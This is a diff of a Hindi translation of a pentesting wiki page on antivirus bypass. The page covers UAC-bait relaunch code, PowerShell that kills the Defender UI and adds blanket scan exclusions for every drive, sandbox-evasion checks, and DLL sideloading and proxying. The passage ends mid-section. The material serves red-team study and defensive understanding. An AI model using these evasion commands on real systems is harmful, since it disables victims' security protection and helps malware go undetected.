@@ -1,21 +1,21 @@
-# Antivirus (AV) Bypass
+# <span class="translation-source-anchor" id="antivirus-av-bypass"></span>एंटीवायरस (AV) बाईपास
 
 {{#include ../banners/hacktricks-training.md}}
 
-**यह पेज मूल रूप से** [**@m2rc_p**](https://twitter.com/m2rc_p)** ने लिखा था!**
+**यह पेज मूल रूप से** [**@m2rc_p**](https://twitter.com/m2rc_p)**!** ने लिखा था
 
-## Defender को रोकना
+## <span class="translation-source-anchor" id="stop-defender"></span>डिफेंडर को रोकना
 
-- [defendnot](https://github.com/es3n1n/defendnot): Windows Defender को काम करने से रोकने वाला टूल।
-- [no-defender](https://github.com/es3n1n/no-defender): किसी दूसरे AV का रूप धारण करके Windows Defender को काम करने से रोकने वाला टूल।
-- [अगर आप admin हैं, तो Defender को disable करें](basic-powershell-for-pentesters/README.md)
+- [defendnot](https://github.com/es3n1n/defendnot): Windows Defender को काम करने से रोकने वाला एक टूल।
+- [no-defender](https://github.com/es3n1n/no-defender): Windows Defender को किसी दूसरे AV की नकल करके काम करने से रोकने वाला एक टूल।
+- [अगर आप एडमिन हैं, तो Defender को निष्क्रिय करें](basic-powershell-for-pentesters/README.md)
 
-### Defender से छेड़छाड़ करने से पहले installer-शैली का UAC bait
+### <span class="translation-source-anchor" id="installer-style-uac-bait-before-tampering-with-defender"></span>Defender से छेड़छाड़ करने से पहले इंस्टॉलर-शैली का UAC झाँसा
 
-गेम चीट के रूप में सामने आने वाले सार्वजनिक loaders अक्सर unsigned Node.js/Nexe installers के रूप में आते हैं, जो पहले **उपयोगकर्ता से elevation की अनुमति मांगते हैं** और उसके बाद ही Defender को निष्क्रिय करते हैं। यह प्रक्रिया सरल है:
+गेम चीट्स का रूप धारण करने वाले सार्वजनिक लोडर अक्सर बिना हस्ताक्षर वाले Node.js/Nexe इंस्टॉलर के रूप में आते हैं, जो पहले **उपयोगकर्ता से उच्चतर अनुमतियाँ माँगते हैं** और उसके बाद ही Defender को निष्क्रिय करते हैं। प्रक्रिया सरल है:
 
-1. `net session` से जाँचें कि संदर्भ administrative है या नहीं। यह command तभी सफल होती है जब caller के पास admin अधिकार हों, इसलिए विफलता का मतलब है कि loader एक standard user के रूप में चल रहा है।
-2. मूल command line को बनाए रखते हुए, अपेक्षित UAC consent prompt दिखाने के लिए `RunAs` verb के साथ इसे तुरंत फिर से launch करें।
+1. `net session` से एडमिन संदर्भ की जाँच करें। यह कमांड तभी सफल होता है जब चलाने वाले के पास एडमिन अधिकार हों, इसलिए विफलता का अर्थ है कि लोडर सामान्य उपयोगकर्ता के रूप में चल रहा है।
+2. मूल कमांड लाइन को बरकरार रखते हुए, अपेक्षित UAC सहमति संकेत दिखाने के लिए तुरंत `RunAs` वर्ब के साथ इसे दोबारा लॉन्च करें।
 
 ```powershell
 if (-not (net session 2>$null)) {
@@ -24,11 +24,11 @@ if (-not (net session 2>$null)) {
 }
 ```
 
-पीड़ित पहले से ही मानते हैं कि वे “क्रैक किया हुआ” सॉफ़्टवेयर इंस्टॉल कर रहे हैं, इसलिए वे आमतौर पर प्रॉम्प्ट स्वीकार कर लेते हैं और malware को Defender की policy बदलने के लिए ज़रूरी अधिकार मिल जाते हैं।<sup>[[26]](#references)</sup>
+पीड़ित पहले से ही मानते हैं कि वे “क्रैक किया हुआ” सॉफ़्टवेयर इंस्टॉल कर रहे हैं, इसलिए वे आमतौर पर संकेत स्वीकार कर लेते हैं। इससे मैलवेयर को Defender की नीति बदलने के लिए ज़रूरी अधिकार मिल जाते हैं।<sup>[[26]](#references)</sup>
 
-### हर drive letter के लिए व्यापक `MpPreference` exclusions
+### <span class="translation-source-anchor" id="blanket-mppreference-exclusions-for-every-drive-letter"></span>हर ड्राइव अक्षर के लिए व्यापक `MpPreference` अपवाद
 
-Elevated access मिलने के बाद, GachiLoader-style chains सेवा को पूरी तरह बंद करने के बजाय Defender के blind spots को अधिकतम करते हैं। Loader पहले GUI watchdog (`taskkill /F /IM SecHealthUI.exe`) को बंद करता है और फिर **बेहद व्यापक exclusions** जोड़ता है, ताकि हर user profile, system directory और removable disk को scan न किया जा सके:
+अधिक अधिकार मिलने के बाद, GachiLoader-शैली की शृंखलाएँ सेवा को पूरी तरह बंद करने के बजाय Defender के ब्लाइंड स्पॉट को अधिकतम करती हैं। लोडर पहले GUI वॉचडॉग को समाप्त करता है (`taskkill /F /IM SecHealthUI.exe`), फिर **बेहद व्यापक अपवाद** जोड़ता है, ताकि हर उपयोगकर्ता प्रोफ़ाइल, सिस्टम डायरेक्टरी और हटाई जा सकने वाली डिस्क को स्कैन न किया जा सके:
 
 ```powershell
 $targets = @('C:\Users\', 'C:\ProgramData\', 'C:\Windows\')
@@ -37,46 +37,46 @@ $targets | Sort-Object -Unique | ForEach-Object { Add-MpPreference -ExclusionPat
 Add-MpPreference -ExclusionExtension '.sys'
 ```
 
-मुख्य अवलोकन:
+मुख्य टिप्पणियाँ:
 
-- यह loop हर mounted filesystem (D:\, E:\, USB sticks आदि) पर चलता है, इसलिए **डिस्क पर कहीं भी बाद में रखा गया कोई भी payload अनदेखा रह जाता है**।
-- `.sys` extension को exclude करना भविष्य को ध्यान में रखकर किया गया है—हमलावर बाद में Defender को दोबारा छुए बिना unsigned drivers लोड करने का विकल्प सुरक्षित रखते हैं।
-- सभी बदलाव `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions` के अंतर्गत होते हैं, जिससे बाद के stages यह पुष्टि कर सकते हैं कि exclusions बने हुए हैं या उन्हें बिना UAC दोबारा ट्रिगर किए बढ़ा सकते हैं।
+- यह लूप हर माउंटेड फ़ाइल सिस्टम (D:\, E:\, USB स्टिक आदि) पर चलता है, ताकि **डिस्क पर कहीं भी आगे चलकर छोड़े गए पेलोड को अनदेखा किया जाए**।
+- `.sys` एक्सटेंशन का अपवाद भविष्य को ध्यान में रखकर जोड़ा गया है—हमलावर Defender को दोबारा छुए बिना बाद में बिना हस्ताक्षर वाले ड्राइवर लोड करने का विकल्प सुरक्षित रखते हैं।
+- सभी बदलाव `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions` के अंतर्गत किए जाते हैं, जिससे बाद के चरण पुष्टि कर सकते हैं कि अपवाद बने हुए हैं, या UAC को फिर से सक्रिय किए बिना उनका विस्तार कर सकते हैं।
 
-चूँकि Defender की कोई service बंद नहीं की जाती, इसलिए साधारण health checks लगातार “antivirus active” दिखाते रहते हैं, जबकि real-time inspection उन paths को कभी जाँचता ही नहीं।<sup>[[26]](#references)</sup>
+चूँकि Defender की कोई सेवा बंद नहीं होती, सतही स्वास्थ्य-जाँचें यह रिपोर्ट करती रहती हैं कि “एंटीवायरस सक्रिय है”, भले ही रीयल-टाइम निरीक्षण उन रास्तों को कभी स्कैन न करे।<sup>[[26]](#references)</sup>
 
-## **AV Evasion की कार्यप्रणाली**
+## <span class="translation-source-anchor" id="av-evasion-methodology"></span>**AV से बचने की कार्यप्रणाली**
 
-वर्तमान में, AVs यह जाँचने के लिए अलग-अलग तरीके इस्तेमाल करते हैं कि कोई file malicious है या नहीं: static detection, dynamic analysis, और अधिक उन्नत EDRs के लिए behavioural analysis।
+फ़िलहाल, AV यह जाँचने के लिए अलग-अलग तरीके इस्तेमाल करते हैं कि कोई फ़ाइल दुर्भावनापूर्ण है या नहीं: स्थिर पहचान, गतिशील विश्लेषण और अधिक उन्नत EDR में व्यवहारगत विश्लेषण।
 
-### **स्थिर पहचान**
+### <span class="translation-source-anchor" id="static-detection"></span>**स्थिर पहचान**
 
-स्थिर पहचान में binary या script में ज्ञात malicious strings या byte arrays को flag किया जाता है, और file से ही जानकारी भी निकाली जाती है (जैसे file description, company name, digital signatures, icon, checksum आदि)। इसका मतलब है कि ज्ञात public tools का इस्तेमाल करने पर आपके पकड़े जाने की संभावना बढ़ सकती है, क्योंकि उनका शायद पहले ही विश्लेषण करके उन्हें malicious के रूप में flag किया जा चुका है। इस तरह की पहचान से बचने के कुछ तरीके हैं:
+स्थिर पहचान में किसी बाइनरी या स्क्रिप्ट में ज्ञात दुर्भावनापूर्ण स्ट्रिंग या बाइट्स के क्रम को चिह्नित किया जाता है। साथ ही, फ़ाइल से ही जानकारी निकाली जाती है (जैसे फ़ाइल विवरण, कंपनी का नाम, डिजिटल हस्ताक्षर, आइकन, चेकसम आदि)। इसका मतलब है कि जाने-माने सार्वजनिक टूल इस्तेमाल करने पर आपके पकड़े जाने की संभावना अधिक हो सकती है, क्योंकि संभवतः उनका विश्लेषण करके उन्हें दुर्भावनापूर्ण के रूप में चिह्नित किया जा चुका है। इस तरह की पहचान से बचने के कुछ तरीके हैं:
 
-- **Encryption**
+- **एन्क्रिप्शन**
 
-अगर आप binary को encrypt करते हैं, तो AV के पास आपके program को पहचानने का कोई तरीका नहीं होगा, लेकिन आपको program को memory में decrypt करके चलाने के लिए किसी तरह के loader की ज़रूरत होगी।
+यदि आप बाइनरी को एन्क्रिप्ट करते हैं, तो AV के लिए आपके प्रोग्राम का पता लगाने का कोई तरीका नहीं होगा, लेकिन प्रोग्राम को डिक्रिप्ट करके मेमोरी में चलाने के लिए आपको किसी प्रकार के लोडर की आवश्यकता होगी।
 
-- **Obfuscation**
+- **ऑबफ़स्केशन**
 
-कभी-कभी AV से बच निकलने के लिए अपनी binary या script में कुछ strings बदलना ही काफ़ी होता है, लेकिन आप क्या obfuscate करने की कोशिश कर रहे हैं, इसके आधार पर इसमें काफ़ी समय लग सकता है।
+कभी-कभी AV से बच निकलने के लिए आपको बस अपनी बाइनरी या स्क्रिप्ट में कुछ स्ट्रिंग बदलने होते हैं, लेकिन आप क्या छिपाने की कोशिश कर रहे हैं, उसके आधार पर यह काम समय लेने वाला हो सकता है।
 
-- **Custom tooling**
+- **कस्टम टूलिंग**
 
-अगर आप अपने tools खुद विकसित करते हैं, तो उनकी कोई ज्ञात bad signatures नहीं होंगी, लेकिन इसमें बहुत समय और मेहनत लगती है।
+यदि आप अपने टूल खुद विकसित करते हैं, तो कोई ज्ञात खराब सिग्नेचर नहीं होंगे, लेकिन इसमें बहुत समय और मेहनत लगती है।
 
 > [!TIP]
-> Windows Defender की static detection के विरुद्ध जाँच करने का एक अच्छा तरीका [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck) है। यह file को कई segments में बाँटता है और फिर Defender से हर segment को अलग-अलग scan करवाता है। इस तरह यह आपको बता सकता है कि आपकी binary में कौन-सी strings या bytes flag हुई हैं।
+> Windows Defender की स्थिर पहचान के विरुद्ध जाँच करने का एक अच्छा तरीका [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck) है। यह मूलतः फ़ाइल को कई खंडों में बाँटता है और फिर Defender से हर खंड को अलग-अलग स्कैन करवाता है। इस तरह, यह आपको ठीक-ठीक बता सकता है कि आपकी बाइनरी में कौन-सी स्ट्रिंग या बाइट चिह्नित की गई हैं।
 
-मैं व्यावहारिक AV Evasion के बारे में यह [YouTube playlist](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) देखने की पुरज़ोर सलाह देता हूँ।
+व्यावहारिक AV से बचाव के बारे में इस [YouTube प्लेलिस्ट](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) को देखने की मैं ज़ोरदार सलाह देता हूँ।
 
-### Static classifiers के लिए Offline PE-feature tests
+### <span class="translation-source-anchor" id="offline-pe-feature-tests-for-static-classifiers"></span>स्थिर क्लासिफ़ायर के लिए ऑफ़लाइन PE-फ़ीचर परीक्षण
 
-Packed या encrypted payload bytes, static classifier के लिए इनपुट का सिर्फ़ एक हिस्सा हैं। EMBER2024, imports, exports, sections, headers और Authenticode data सहित PE features निकालता है।<sup>[[48]](#references)</sup> एक loader experiment में, 141 साधारण दिखने वाले imports जोड़ने से EMBER2024 का malicious score 93% घट गया, जबकि malware से जुड़े imports ने इसे बढ़ा दिया। यह उस model और उन samples का परिणाम है, किसी विशेष AV/EDR product को भरोसेमंद ढंग से bypass करने का तरीका नहीं।<sup>[[50]](#references)</sup>
+पैक किए गए या एन्क्रिप्ट किए गए पेलोड बाइट, स्थिर क्लासिफ़ायर के लिए केवल एक इनपुट हैं। EMBER2024 आयात, निर्यात, सेक्शन, हेडर और Authenticode डेटा सहित PE फ़ीचर निकालता है।<sup>[[48]](#references)</sup> एक लोडर प्रयोग में, 141 सामान्य दिखने वाले आयात जोड़ने से EMBER2024 का दुर्भावनापूर्ण स्कोर 93% घट गया, जबकि मैलवेयर से जुड़े आयातों ने इसे बढ़ा दिया। यह उस मॉडल और उन नमूनों का परिणाम है, किसी विशिष्ट AV/EDR उत्पाद को भरोसेमंद ढंग से बायपास करने का तरीका नहीं।<sup>[[50]](#references)</sup>
 
-किसी अधिकृत loader test के लिए, payload और execution path को एक जैसा रखें, हर variant में एक ही इच्छित build variable बदलें, और scores की तुलना offline करें। बने हुए PE features की जाँच करें, क्योंकि build में बदलाव एक से अधिक feature groups को प्रभावित कर सकता है।<sup>[[49]](#references)[[50]](#references)</sup> चुने हुए Win32 APIs को reachable code से call करें, ताकि इच्छित imports IAT में बने रहें। किसी fixed camouflage function के बजाय, builds के बीच चयन बदलें और call sites अलग-अलग जगहों पर रखें, क्योंकि fixed function signature बन सकता है। Experiment में valid code signing, export entries और `.pdata` को बड़ा करने वाले अधिक functions के साथ scores कम होने की भी जानकारी दी गई; invalid signing का असर बहुत कम था और `.pdata` का असर छोटा था।<sup>[[50]](#references)</sup>
+अधिकृत लोडर परीक्षण के लिए, पेलोड और निष्पादन पथ को अपरिवर्तित रखें, हर वैरिएंट में केवल एक इच्छित बिल्ड वैरिएबल बदलें, और स्कोर की ऑफ़लाइन तुलना करें। परिणामी PE फ़ीचर की जाँच करें, क्योंकि बिल्ड में बदलाव एक से अधिक फ़ीचर समूहों को प्रभावित कर सकता है।<sup>[[49]](#references)[[50]](#references)</sup> इच्छित आयातों को IAT में बनाए रखने के लिए, चुने हुए Win32 API को ऐसे कोड से कॉल करें जिस तक पहुँचा जा सके। चयन में बदलाव करें और कॉल साइट को अलग-अलग बिल्ड में बाँटें; इसके बजाय कोई निश्चित छद्मावरण फ़ंक्शन न बनाएँ, जो स्वयं सिग्नेचर बन सकता है। प्रयोग में यह भी बताया गया कि वैध कोड साइनिंग, एक्सपोर्ट एंट्रीज़ और `.pdata` को बड़ा करने वाले अधिक फ़ंक्शन से स्कोर कम हुए; अवैध साइनिंग का प्रभाव मामूली था, और `.pdata` का प्रभाव भी छोटा था।<sup>[[50]](#references)</sup>
 
-`thrember` package feature extraction और benchmark models देता है। इसे install करने के बाद, किसी मौजूदा `models` directory के साथ `thrember.download_models("models")` चलाएँ, फिर scorer को उसकी parent directory से चलाएँ: download helper current working directory बदल देता है। PE classifier, builds को किसी scanning service पर भेजे बिना, उनकी directory का score निकाल सकता है:<sup>[[48]](#references)</sup>
+`thrember` पैकेज फ़ीचर निष्कर्षण और बेंचमार्क मॉडल उपलब्ध कराता है। इसे इंस्टॉल करने के बाद, मौजूदा `models` डायरेक्टरी के साथ `thrember.download_models("models")` का उपयोग करें, फिर इसकी पैरेंट डायरेक्टरी से स्कोरर चलाएँ: डाउनलोड हेल्पर मौजूदा कार्यशील डायरेक्टरी बदल देता है। PE क्लासिफ़ायर स्कैनिंग सेवा पर सबमिट किए बिना बिल्ड की किसी डायरेक्टरी का स्कोर निकाल सकता है:<sup>[[48]](#references)</sup>
 
 ```python
 from pathlib import Path
@@ -88,48 +88,48 @@ for sample in sorted(Path("builds").glob("*.exe")):
     print(sample, thrember.predict_sample(model, sample.read_bytes()))
 ```
 
-तुलना के दौरान model और feature-extractor के versions एक जैसे रखें। कम offline score सिर्फ़ यह दिखाता है कि यह classifier बदले हुए binary पर कैसी प्रतिक्रिया देता है; इससे behavioral analysis, emulation या किसी vendor के अलग model से बच निकलना साबित नहीं होता।<sup>[[49]](#references)[[50]](#references)</sup> [virtualized payloads में per-build polymorphism और outer-binary camouflage](virtualized-payload-execution.md#camouflaging-the-outer-go-executable) के लिए, अलग execution model देखें।
+तुलना के दौरान मॉडल और फ़ीचर-एक्सट्रैक्टर के संस्करण स्थिर रखें। कम ऑफ़लाइन स्कोर केवल यह दिखाता है कि बदली हुई बाइनरी पर यह क्लासिफ़ायर कैसी प्रतिक्रिया देता है; यह व्यवहार विश्लेषण, एम्युलेशन, या किसी विक्रेता के अलग मॉडल से बच निकलने का प्रमाण नहीं है।<sup>[[49]](#references)[[50]](#references)</sup> [वर्चुअलाइज़्ड पेलोड में प्रति-बिल्ड बहुरूपता और बाहरी बाइनरी का छद्मावरण](virtualized-payload-execution.md#camouflaging-the-outer-go-executable) के लिए, अलग निष्पादन मॉडल देखें।
 
-### **Dynamic analysis**
+### <span class="translation-source-anchor" id="dynamic-analysis"></span>**डायनेमिक विश्लेषण**
 
-Dynamic analysis तब होती है जब AV आपके binary को sandbox में चलाता है और दुर्भावनापूर्ण गतिविधियों पर नज़र रखता है (जैसे, आपके browser के passwords को decrypt करके पढ़ने की कोशिश करना, LSASS का minidump लेना, आदि)। इस पर काम करना थोड़ा मुश्किल हो सकता है, लेकिन sandboxes से बचने के लिए आप ये तरीके अपना सकते हैं।
+डायनेमिक विश्लेषण में AV आपके बाइनरी को सैंडबॉक्स में चलाता है और दुर्भावनापूर्ण गतिविधियों पर नज़र रखता है (जैसे, आपके ब्राउज़र के पासवर्ड डिक्रिप्ट करके पढ़ने की कोशिश करना, LSASS का मिनीडंप लेना आदि)। इस हिस्से के साथ काम करना थोड़ा मुश्किल हो सकता है, लेकिन सैंडबॉक्स से बचने के लिए आप ये कुछ चीज़ें कर सकते हैं।
 
-- **Execution से पहले sleep करना** इसे कैसे implement किया गया है, इस पर निर्भर करते हुए, AV की dynamic analysis को bypass करने का यह एक अच्छा तरीका हो सकता है। AV के पास files scan करने के लिए बहुत कम समय होता है, ताकि user का workflow बाधित न हो; इसलिए, लंबे समय तक sleep करने से binaries का analysis बाधित हो सकता है। समस्या यह है कि कई AV sandboxes, इसे कैसे implement किया गया है उसके आधार पर, sleep को छोड़ सकते हैं।
-- **Machine के resources जाँचना** आमतौर पर sandboxes के पास काम करने के लिए बहुत कम resources होते हैं (जैसे, < 2GB RAM), वरना वे user की machine को धीमा कर सकते हैं। आप यहाँ काफ़ी रचनात्मक भी हो सकते हैं, उदाहरण के लिए CPU का तापमान या fan की गति जाँचना—sandbox में हर चीज़ implement नहीं की गई होगी।
-- **Machine-specific checks** अगर आप किसी ऐसे user को target करना चाहते हैं जिसका workstation "contoso.local" domain से जुड़ा है, तो computer का domain जाँचकर देख सकते हैं कि वह आपके बताए domain से मेल खाता है या नहीं। अगर मेल नहीं खाता, तो आपका program exit कर सकता है।
+- **चलाने से पहले प्रतीक्षा करें** इसके कार्यान्वयन के तरीके के आधार पर, यह AV के डायनेमिक विश्लेषण को बायपास करने का एक बेहतरीन तरीका हो सकता है। AV के पास फ़ाइलों को स्कैन करने के लिए बहुत कम समय होता है, ताकि उपयोगकर्ता के काम में बाधा न आए। इसलिए, लंबे समय तक स्लीप का उपयोग बाइनरी के विश्लेषण में रुकावट डाल सकता है। समस्या यह है कि कई AV सैंडबॉक्स, इसके कार्यान्वयन के तरीके के आधार पर, स्लीप को छोड़ सकते हैं।
+- **मशीन के संसाधनों की जाँच** आम तौर पर सैंडबॉक्स में काम करने के लिए बहुत कम संसाधन होते हैं (जैसे, < 2GB RAM), क्योंकि इससे उपयोगकर्ता की मशीन धीमी हो सकती है। यहाँ आप काफ़ी रचनात्मक भी हो सकते हैं—उदाहरण के लिए, CPU का तापमान या पंखे की गति जाँचकर। सैंडबॉक्स में हर चीज़ लागू नहीं होगी।
+- **मशीन-विशिष्ट जाँच** अगर आप ऐसे उपयोगकर्ता को लक्ष्य बनाना चाहते हैं जिसका वर्कस्टेशन "contoso.local" डोमेन से जुड़ा है, तो आप कंप्यूटर का डोमेन जाँचकर देख सकते हैं कि वह आपके निर्दिष्ट डोमेन से मेल खाता है या नहीं। अगर मेल नहीं खाता, तो आपका प्रोग्राम बाहर निकल सकता है।
 
-पता चला है कि Microsoft Defender के Sandbox computername का नाम HAL9TH है। इसलिए, detonation से पहले अपने malware में computer name जाँच सकते हैं। अगर नाम HAL9TH से मेल खाता है, तो इसका मतलब है कि आप Defender के sandbox के अंदर हैं; ऐसे में आपका program exit कर सकता है।
+पता चला है कि Microsoft Defender के सैंडबॉक्स कंप्यूटर का नाम HAL9TH है। इसलिए, डिटोनेशन से पहले आप अपने मैलवेयर में कंप्यूटर का नाम जाँच सकते हैं। अगर नाम HAL9TH से मेल खाता है, तो इसका मतलब है कि आप Defender के सैंडबॉक्स में हैं; ऐसे में आपका प्रोग्राम बाहर निकल सकता है।
 
 <figure><img src="../images/image (209).png" alt=""><figcaption><p>स्रोत: <a href="https://youtu.be/StSLxFbVz0M?t=1439">https://youtu.be/StSLxFbVz0M?t=1439</a></p></figcaption></figure>
 
-Sandboxes के विरुद्ध इस्तेमाल करने के लिए [@mgeeky](https://twitter.com/mariuszbit) के कुछ और बेहतरीन सुझाव:
+सैंडबॉक्स के विरुद्ध काम करने के लिए [@mgeeky](https://twitter.com/mariuszbit) की कुछ और बेहतरीन सलाह
 
-<figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Red Team VX Discord</a> #malware-dev channel</p></figcaption></figure>
+<figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Red Team VX Discord</a> #malware-dev चैनल</p></figcaption></figure>
 
-जैसा कि हमने इस post में पहले कहा है, **public tools** अंततः **detect हो जाएंगे**, इसलिए आपको खुद से एक सवाल पूछना चाहिए:
+जैसा कि हमने इस पोस्ट में पहले कहा है, **सार्वजनिक टूल** आखिरकार **पहचाने जाने लगेंगे**, इसलिए आपको खुद से एक सवाल पूछना चाहिए:
 
-उदाहरण के लिए, अगर आप LSASS dump करना चाहते हैं, तो **क्या आपको सच में mimikatz का इस्तेमाल करना ज़रूरी है**? या आप कोई ऐसा दूसरा project इस्तेमाल कर सकते हैं जो कम जाना-पहचाना हो और LSASS dump भी करता हो?
+उदाहरण के लिए, अगर आप LSASS डंप करना चाहते हैं, तो **क्या आपको वाकई mimikatz का उपयोग करने की ज़रूरत है**? या फिर आप किसी ऐसे दूसरे प्रोजेक्ट का उपयोग कर सकते हैं जो कम जाना-पहचाना हो और LSASS का डंप भी लेता हो।
 
-संभवतः दूसरा विकल्प सही है। उदाहरण के तौर पर mimikatz को लें—यह AVs और EDRs द्वारा सबसे ज़्यादा flag किए जाने वाले malware में से एक है, शायद सबसे ज़्यादा। यह project अपने आप में बहुत शानदार है, लेकिन AVs से बचने के लिए इसके साथ काम करना बेहद मुश्किल है। इसलिए, अपना काम करने के लिए alternatives खोजें।
+शायद दूसरा विकल्प ही सही है। उदाहरण के तौर पर mimikatz को लें—AV और EDR द्वारा सबसे ज़्यादा फ़्लैग किए जाने वाले मैलवेयर में से यह शायद एक है, या शायद सबसे ज़्यादा। यह प्रोजेक्ट अपने आप में बहुत शानदार है, लेकिन AV से बचने के लिए इसके साथ काम करना बेहद मुश्किल है। इसलिए, जो हासिल करना चाहते हैं उसके विकल्प तलाशें।
 
 > [!TIP]
-> Evasion के लिए अपने payloads में बदलाव करते समय, Defender में **automatic sample submission बंद करना** न भूलें। और कृपया, अगर आपका लक्ष्य लंबे समय तक evasion हासिल करना है, तो **VIRUSTOTAL पर UPLOAD न करें**। अगर आप जाँचना चाहते हैं कि कोई खास AV आपके payload को detect करता है या नहीं, तो उसे VM पर install करें, automatic sample submission बंद करने की कोशिश करें और नतीजे से संतुष्ट होने तक वहीं test करें।
+> बचाव के लिए अपने पेलोड में बदलाव करते समय, Defender में **स्वचालित सैंपल सबमिशन बंद करना** न भूलें। और कृपया, सच में, अगर आपका लक्ष्य लंबे समय तक बचाव हासिल करना है, तो **VIRUSTOTAL पर अपलोड बिल्कुल न करें**। अगर आप जाँचना चाहते हैं कि कोई खास AV आपके पेलोड को पहचानता है या नहीं, तो उसे VM पर इंस्टॉल करें, स्वचालित सैंपल सबमिशन बंद करने की कोशिश करें और परिणाम से संतुष्ट होने तक वहीं उसका परीक्षण करें।
 
-## EXEs vs DLLs
+## <span class="translation-source-anchor" id="exes-vs-dlls"></span>EXE बनाम DLL
 
-जब भी संभव हो, evasion के लिए हमेशा **DLLs का इस्तेमाल प्राथमिकता से करें**। मेरे अनुभव में, DLL files आमतौर पर **काफ़ी कम detect और analyze** होती हैं, इसलिए कुछ मामलों में detection से बचने के लिए यह एक आसान तरकीब है (बशर्ते आपके payload को DLL के रूप में चलाने का कोई तरीका हो)।
+जब भी संभव हो, बचाव के लिए हमेशा **DLL का उपयोग प्राथमिकता से करें**। मेरे अनुभव में, DLL फ़ाइलें आम तौर पर **काफ़ी कम पहचानी जाती हैं** और उनका विश्लेषण भी कम होता है। इसलिए, कुछ मामलों में पहचान से बचने के लिए यह एक बहुत आसान तरकीब है (बेशक, अगर आपके पेलोड को DLL के रूप में चलाने का कोई तरीका हो)।
 
-जैसा कि इस image में दिखाया गया है, Havoc के एक DLL Payload की antiscan.me पर detection rate 4/26 है, जबकि EXE payload की detection rate 7/26 है।
+जैसा कि हम इस चित्र में देख सकते हैं, Havoc के DLL पेलोड की antiscan.me पर पहचान दर 4/26 है, जबकि EXE पेलोड की पहचान दर 7/26 है।
 
-<figure><img src="../images/image (1130).png" alt=""><figcaption><p>एक सामान्य Havoc EXE payload और सामान्य Havoc DLL की antiscan.me पर तुलना</p></figcaption></figure>
+<figure><img src="../images/image (1130).png" alt=""><figcaption><p>antiscan.me पर सामान्य Havoc EXE पेलोड बनाम सामान्य Havoc DLL की तुलना</p></figcaption></figure>
 
-अब हम DLL files के साथ इस्तेमाल की जा सकने वाली कुछ तरकीबें दिखाएँगे, जिनसे आप और ज़्यादा stealthy बन सकते हैं।
+अब हम DLL फ़ाइलों के साथ इस्तेमाल की जा सकने वाली कुछ तरकीबें दिखाएँगे, जिनसे आप कहीं अधिक छिपकर काम कर सकते हैं।
 
-## DLL Sideloading & Proxying
+## <span class="translation-source-anchor" id="dll-sideloading--proxying"></span>DLL साइडलोडिंग और प्रॉक्सीइंग
 
-**DLL Sideloading**, loader द्वारा इस्तेमाल किए जाने वाले DLL search order का फ़ायदा उठाता है। इसके लिए victim application और malicious payload(s) को एक ही directory में रखा जाता है।
+**DLL साइडलोडिंग** लोडर द्वारा उपयोग किए जाने वाले DLL खोज क्रम का लाभ उठाती है। इसके लिए पीड़ित एप्लिकेशन और दुर्भावनापूर्ण पेलोड को एक साथ रखा जाता है।
 
-[Siofra](https://github.com/Cybereason/siofra) और नीचे दी गई PowerShell script का इस्तेमाल करके, DLL Sideloading के प्रति संवेदनशील programs खोज सकते हैं:
+आप [Siofra](https://github.com/Cybereason/siofra) और निम्नलिखित PowerShell स्क्रिप्ट का उपयोग करके DLL साइडलोडिंग के प्रति संवेदनशील प्रोग्राम ढूँढ़ सकते हैं:
 
 ```bash
 Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForEach-Object {
@@ -138,17 +138,17 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 }
 ```
 
-यह command "C:\Program Files\\" के अंदर DLL hijacking के प्रति संवेदनशील programs की सूची और उन DLL files को दिखाएगा जिन्हें वे load करने की कोशिश करते हैं।
+यह कमांड "C:\Program Files\\" के अंदर DLL hijacking के प्रति संवेदनशील प्रोग्रामों और उन DLL फ़ाइलों की सूची दिखाएगा जिन्हें वे लोड करने की कोशिश करते हैं।
 
-मैं अत्यधिक recommend करता हूँ कि आप खुद **DLL Hijackable/Sideloadable programs को explore करें**। सही तरीके से की गई यह technique काफ़ी stealthy होती है, लेकिन अगर आप publicly known DLL Sideloadable programs का इस्तेमाल करते हैं, तो आसानी से पकड़े जा सकते हैं।
+मैं आपको **खुद DLL Hijackable/Sideloadable प्रोग्रामों को खोजने** की पुरज़ोर सलाह देता हूँ। सही तरीके से की जाए तो यह तकनीक काफ़ी छिपी रहती है, लेकिन सार्वजनिक रूप से ज्ञात DLL Sideloadable प्रोग्रामों का उपयोग करने पर आप आसानी से पकड़े जा सकते हैं।
 
-सिर्फ़ program के अपेक्षित नाम वाली malicious DLL रखने से आपका payload load नहीं होगा, क्योंकि program उस DLL में कुछ खास functions की अपेक्षा करता है। इस समस्या को ठीक करने के लिए, हम **DLL Proxying/Forwarding** नाम की एक और technique का इस्तेमाल करेंगे।
+किसी प्रोग्राम द्वारा लोड किए जाने की अपेक्षा वाले नाम से दुर्भावनापूर्ण DLL रखने भर से आपका payload लोड नहीं होगा, क्योंकि प्रोग्राम उस DLL के अंदर कुछ विशिष्ट फ़ंक्शन की अपेक्षा करता है। इस समस्या को ठीक करने के लिए, हम **DLL Proxying/Forwarding** नाम की एक और तकनीक का उपयोग करेंगे।
 
-**DLL Proxying** program द्वारा की गई calls को proxy (और malicious) DLL से original DLL तक forward करता है। इससे program की functionality बनी रहती है और आपका payload execute किया जा सकता है।
+**DLL Proxying** प्रोग्राम द्वारा की गई कॉल को proxy (और दुर्भावनापूर्ण) DLL से मूल DLL तक पहुँचाता है। इससे प्रोग्राम की कार्यक्षमता बनी रहती है और आपके payload का निष्पादन संभालना संभव होता है।
 
-मैं [@flangvik](https://twitter.com/Flangvik/) के [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) project का इस्तेमाल करूँगा।
+मैं [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) प्रोजेक्ट का उपयोग करूँगा, जिसे [@flangvik](https://twitter.com/Flangvik/) ने बनाया है।
 
-ये वे steps हैं जिनका मैंने पालन किया:
